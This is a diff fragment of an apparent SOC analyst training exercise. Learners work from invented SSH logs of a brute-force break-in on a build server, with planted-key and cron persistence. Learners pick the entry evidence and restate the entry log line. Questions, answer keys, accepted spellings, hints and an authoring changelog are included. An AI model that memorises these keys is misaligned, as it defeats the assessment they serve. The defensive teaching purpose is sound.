+    "why": "The failures-then-success from one address show the password was guessed, and the key file changing five minutes later shows the key came after. The 18 July logon is the CI runner using the approved key, as the Key register says. The 21 July key logon is the tempting one: it is the attacker, but it uses the planted key a day after the break-in. That logon, the crontab and the process all show what the attacker did next, not how they got in.",
+    "o": "Done when: you have ticked only the facts that show how the first entry happened, not what was done afterwards.",
+    "help": {
+     "why": "A conclusion needs evidence that would convince someone who was not there. Events from after the break-in show impact, not entry.",
+     "h1": "For each option, ask what it shows about the way in.",
+     "h3": "Write down the way in you chose. For each option, find its lines and ask two things: does it bear on that way in, and what does it show about it? Keep the facts that show it, and the fact that rules out the other explanation."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Worked example",
+      "find": "how the findings compose into a story, in order"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the times and source addresses"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the modification time on the first line"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this when writing up a conclusion: picks the facts that prove how entry happened and keeps later attacker activity out of that proof, because L2 will test each one.",
+     "job": "Tick the facts that show, or rule out, the way in that you named on the last step.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will choose the facts that prove the way in you named on the last step.\nAt the end your conclusion rests on the facts that bear on the entry itself."
+      },
+      {
+       "k": "where",
+       "x": "In the auth.log extract, find the line or lines each option describes and note the time and the address.\nRead each option against the lines it names, one at a time.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "The key file block has a listing line, then one line per key.\nRead every line, and note the time on the listing line.",
+       "on": "data:1"
+      },
+      {
+       "k": "example",
+       "x": "Invented: the entry is a badge swipe at the side door at 09:15.\nFor each fact, ask what it shows about that swipe.\nWrite your answer beside each fact before you tick."
+      },
+      {
+       "k": "you",
+       "x": "Write down the entry time.\nGo through the six options in order, and for each ask what it shows about the entry itself.\nTick what shows or rules out the way in."
+      },
+      {
+       "k": "check",
+       "x": "This step is scored like the earlier tick step: a wrong tick removes a right one. Tick a fact only if you can say in one sentence what it proves about the moment of entry."
+      }
+     ],
+     "try": {
+      "kind": "multi",
+      "q": "Practise on another server. The attacker uploaded a file through the web application. Tick the facts that show how they got in, or rule out another way in.",
+      "data": {
+       "type": "log",
+       "title": "web-05 events (extract)",
+       "lines": [
+        "14:02:09 POST upload x.php 200",
+        "14:02:09 file created: uploads/x.php",
+        "14:20:15 useradd: new user svc2",
+        "15:10:40 out: 40 MB to 192.0.2.9",
+        "All day: no ssh logons from that IP"
+       ]
+      },
+      "opt": [
+       "The new account svc2 created at 14:20 on the web server",
+       "The x.php upload and the file created in the same second",
+       "A 40 MB outbound transfer to 192.0.2.9 starting at 15:10",
+       "No ssh logons at all from that address during the whole day"
+      ],
+      "key": [
+       1,
+       3
+      ],
+      "yes": "The upload and the file created in the same second show the way in, and the lack of ssh logons rules out the other likely way in. The new account and the large transfer are what the attacker did once inside.",
+      "no": "Ask of each fact whether it shows how they got in or rules out another way in, not whether it looks bad."
+     }
+    }
+   },
+   {
+    "n": 6,
+    "kind": "fill",
+    "t": "Write the entry event as a sentence: type its parts. Give the time as the log line prints it, and the outcome as one word.",
+    "pts": 15,
+    "data": [
+     {
+      "type": "log",
+      "title": "auth.log (extract)",
+      "lines": [
+       "Jul 18 09:02:17 apex-buildserver sshd[18211]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+       "Jul 20 02:41:07 apex-buildserver sshd[21044]: Failed password for invalid user admin from 203.0.113.45 port 41120 ssh2",
+       "Jul 20 02:41:09 apex-buildserver sshd[21047]: Failed password for invalid user test from 203.0.113.45 port 41122 ssh2",
+       "Jul 20 02:41:12 apex-buildserver sshd[21051]: Failed password for invalid user ubuntu from 203.0.113.45 port 41126 ssh2",
+       "[... about 3,000 further Failed password lines from 203.0.113.45 between 02:41 and 03:58, for admin, test, ubuntu, root and deploy ...]",
+       "Jul 20 03:58:29 apex-buildserver sshd[24391]: Failed password for deploy from 203.0.113.45 port 52316 ssh2",
+       "Jul 20 03:58:33 apex-buildserver sshd[24398]: Failed password for deploy from 203.0.113.45 port 52318 ssh2",
+       "Jul 20 03:58:36 apex-buildserver sshd[24410]: Accepted password for deploy from 203.0.113.45 port 52322 ssh2",
+       "Jul 20 03:58:36 apex-buildserver sshd[24410]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)",
+       "Jul 21 11:20:05 apex-buildserver sshd[27733]: Accepted publickey for deploy from 203.0.113.45 port 60218 ssh2"
+      ]
+     }
+    ],
+    "fields": [
+     {
+      "label": "Time, as logged",
+      "ans": "Jul 20 03:58:36",
+      "accept": [
+       "2026-07-20 03:58:36",
+       "03:58:36",
+       "Jul 20 03:58:36 UTC",
+       "Jul 20 03:58:36Z",
+       "Jul 20, 03:58:36",
+       "Jul 20 2026 03:58:36",
+       "20 Jul 03:58:36",
+       "20 July 03:58:36",
+       "July 20 03:58:36",
+       "20 Jul 2026 03:58:36",
+       "20 July 2026 03:58:36",
+       "2026-07-20T03:58:36Z",
+       "2026-07-20T03:58:36",
+       "2026-07-20 03:58:36 UTC",
+       "2026-07-20 03:58:36Z",
+       "03:58:36 UTC",
+       "03:58:36Z"
+      ]
+     },
+     {
+      "label": "Actor: account",
+      "ans": "deploy",
+      "accept": [
+       "deploy user",
+       "the deploy user",
+       "user deploy",
+       "deploy account",
+       "deploy (uid=1001)",
+       "deploy(uid=1001)"
+      ]
+     },
+     {
+      "label": "Actor: source address",
+      "ans": "203.0.113.45",
+      "accept": [
+       "203.0.113.45:52322",
+       "203.0.113.45 port 52322",
+       "203[.]0[.]113[.]45",
+       "203.0.113[.]45"
+      ]
+     },
+     {
+      "label": "Object: host",
+      "ans": "apex-buildserver",
+      "accept": [
+       "apex buildserver",
+       "the apex-buildserver",
+       "host apex-buildserver",
+       "apex-buildserver host",
+       "apex-buildserver (sshd)",
+       "apex-buildserver sshd"
+      ]
+     },
+     {
+      "label": "Outcome",
+      "ans": "success",
+      "accept": [
+       "succeeded",
+       "successful",
+       "accepted",
+       "successful logon",
+       "successful login",
+       "login successful",
+       "logon successful",
+       "login succeeded",
+       "logon succeeded",
+       "accepted password",
+       "allowed",
+       "granted",
+       "logged in"
+      ]
+     }
+    ],
+    "why": "The line 'Jul 20 03:58:36 apex-buildserver sshd[24410]: Accepted password for deploy from 203.0.113.45' gives all five: when, who, what (a password logon), to what and whether it worked. The entry is the one that succeeded after the failures. The lines at 03:58:29 and 03:58:33 are tempting because they are the same account and address, but they say Failed. The 18 July line is the CI runner's normal key logon.",
+    "o": "Done when: the five boxes together read as one sentence: when, who, from where, to what, and whether it worked.",
+    "help": {
+     "why": "The sentence form from T1.2 makes a finding portable. Anyone can read it without opening the log.",
+     "h1": "Choose the one line that is the entry event you proved.",
+     "h3": "Find the entry line you identified two steps ago. Read it left to right: the timestamp, the host that wrote the line, the service, the result word, the account and the source address. Put each part in its box. For the last box, turn the result word into the plain word for whether it worked."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "the three auth.log lines, and what each part of a line means"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the line where the attacker's address first gets in"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this in every ticket: restates the key log line as when, who, what, to what and result, so the reader does not need the raw log.",
+     "job": "Turn the entry line from the log into five values: the time as logged, the account, the address, the host and the outcome.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will turn the entry line from auth.log into the parts of one sentence, one part per box.\nAt the end the entry event can be read and understood by someone who never opens the log."
+      },
+      {
+       "k": "where",
+       "x": "In the auth.log extract, every sshd line is built in the same order.\nRead a few of them and note what each part tells you.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "Under `Authentication`, the three lines to recognise instantly show how a line is laid out.\nRead them, then match the layout to the line you chose.",
+       "on": "reading:Concepts"
+      },
+      {
+       "k": "example",
+       "x": "Invented line: Nov 21 17:05:42 mx-01 sshd[912]: Connection closed by invalid user relay 192.0.2.66 port 60341 [preauth].\nHost: mx-01, the machine that wrote the line, which comes straight after the time.\nOutcome: the connection closed before any login, so the logon did not work. One plain word: failed."
+      },
+      {
+       "k": "you",
+       "x": "Choose the one line that is the entry event you proved in the last two steps.\nCopy the time exactly as the line prints it. Then the account, the address without the port, and the machine name.\nFor the outcome, type one plain word for whether the logon worked."
+      }
+     ],
+     "try": {
+      "kind": "fill",
+      "q": "Practise on another log. Copy two parts of the second Failed line.",
+      "data": {
+       "type": "log",
+       "title": "db-04 auth.log (shortened lines)",
+       "lines": [
+        "Nov 9 06:29:58 Failed for backup",
+        "Nov 9 06:30:15 Failed for report",
+        "Nov 9 06:30:40 Closed by report"
+       ]
+      },
+      "fields": [
+       {
+        "label": "Time, as logged",
+        "key": "Nov 9 06:30:15",
+        "also": [
+         "Nov  9 06:30:15",
+         "06:30:15",
+         "Nov 09 06:30:15"
+        ]
+       },
+       {
+        "label": "Account named after for",
+        "key": "report",
+        "also": [
+         "the report account",
+         "account report",
+         "user report"
+        ]
+       }
+      ],
+      "yes": "The second Failed line is the one at 06:30:15, and the name after for is report. The first Failed line has another time and another account.",
+      "no": "Find the second line that has the word Failed, then copy its time as printed and the name after the word for."
+     }
+    }
+   }
+  ]
+ },
+ "written": [
+  "The apex-buildserver bundle: the source names it but supplies nothing; auth.log extract, crontab, /etc/cron.d, systemd listing, authorized_keys, ps and /proc written around the chapter's cold open and worked example (k.sh cron line, one unknown key, /tmp/.X11/kworker owned by deploy at 380% CPU, sshd lines with deploy and 10.4.2.17).",
+  "The two persistence mechanisms are the deploy crontab and the planted ops@mail key. Decoys: two ordinary /etc/cron.d files, a nightly systemd timer, the approved build-ci@apex key and the miner process itself. The chapter's cold open said 185.156.x.x; documentation address 198.51.100.23 is used, and the brute-forcer is 203.0.113.45.",
+  "Initial access is a guessed password (about 3,000 failures then a success on 20 July at 03:58:36), nine days before today's 29 July as the cold open says; the planted key (04:03:17) follows it. The brute-force count is a summary line in the log, not 3,000 literal lines.",
+  "Task 1 became a multi plus a fill, task 2 a pick plus a multi of evidence, task 3 a fill with five parts. The findings note is not written as free text.",
+  "Desk build (15 Dec 2026): step 1 changed from read-and-tick to a three-box fill on the bundle note (time zone, account, systemd folder; 3 points, taken from step 2, now 27; the rubric line 'Both persistence mechanisms' still holds 50). The Key register now says the approved key belongs to the CI runner at 10.4.2.17, and the register is also shown on steps 4 and 5, so the 18 July logon can be explained from the screen. Step 6: the instruction says the form of the time and the outcome. Wider accepted spellings on steps 3 and 6. The 'why' on steps 2, 3, 5 and 6 now says what is wrong with the tempting answer. A 'Show me how' guide on every step.",
+  "Step guide, batch 2 (22 Dec 2026): every step has a job, cards as points and a practice item (how.try) on other material, none of them the step's own question; no question, option, key or points changed. No card puts a line of code in backticks. All invented, on other hosts: s1 the cloudhost-web bundle note (www-data, /home/ops/.ssh/); s2 web-01 cron.d, a systemd unit and root's keys (three right ticks of five); s3 a jenkins crontab with a wget line (m.py, 192.0.2.77); s4 build-02, where the approved CI key is used from an outside address (no failed passwords, key file unchanged); s5 web-05, a file upload entry (probing, then the upload, then later actions); s6 db-04, a log of failed attempts (second failed line, port 50110). Written by the platform; not reviewed by a practising SOC analyst.",
+  "Step guide, batch 2 verifier fixes (22 Dec 2026): guide content only. Cards and practice items rewritten where they hinted a step's answer, a later answer or the task's verdict, or where an example and its practice shared a case; no question, option, key or points changed. Written by the platform; not reviewed by a practising SOC analyst.",
+  "Round 1 fixes after the batch 2 verifier (22 Dec 2026): V0-C04 steps 2, 4, 5 and 6: step 4 job, cards and practice rewritten as the neutral loop on new evidence; step 2 practice is on shell start-up and accounts; step 5 cards no longer name the kinds left out; step 6 example and practice share no value and its example names no entry method.",
+  "Round 2 fixes after the batch 2 verifier (22 Dec 2026): guide content only. Step 3: the example is a cron.d file with an account field and the practice asks for the download tool and the folder on another layout; step 4: the practice has its own entry ideas (a closed account, a prompt, the console, a shared login) and none of the step's; step 5: the cards and the practice teach 'shows, or rules out, the way in', and the practice log is five lines; step 6: the example asks the host and the outcome, the practice keeps the real field order (time, host, result, for, account) and the long where line is split. No question, option, key or points changed.",
+  "Round 3 fixes after the batch 2 verifier (22 Dec 2026): guide content only. Step 5's practice first line shortened to fit a phone; step 6's practice lines shortened, with the host in the title. No question, option, key or points changed.",
+  "Final pass on V0-C04 (23 Dec 2026): guide content only. Step 2 job, where card, example, you card and hint no longer give the test that separates the right ticks (what a line runs, the register, ordinary jobs and results); step 3 where, example and you cards no longer say where each box's value sits; step 4 job, cards and hints no longer give the order-of-events test, the approved list or the bracket line's count; step 5 reading card replaced by a read-every-line card, and the practice swaps its persistence decoy (a cron file) for a transfer and moves the right ticks; step 6 you card and hint no longer describe the entry line; step 1 do card no longer lists the three facts. No question, option, key, points, step id or order changed. Specialist review lists no error for V0-C04. Written by the platform; not reviewed by a practising SOC analyst.",
+  "Repair round for V0-C04 (23 Dec 2026): the reading no longer says nothing legitimate executes from /tmp or /dev/shm (now rare, and worth explaining) or that a missing .bash_history is evidence of deletion (now an anomaly to explain), in the Concepts table, failure mode 2 and the recap. The done-when lines of steps 2 and 4 now state the outcome only. The where cards of steps 3 and 6 no longer point at the block title or at where each value sits in a line. The six options of step 5 were reworded to 91 to 104 characters, with no new fact beyond the dates already in the log, so the two right ticks no longer stand out by length; the key is unchanged. No step id, order, kind, points or count changed. Written by the platform; not reviewed by a practising SOC analyst."
+ ]
+}
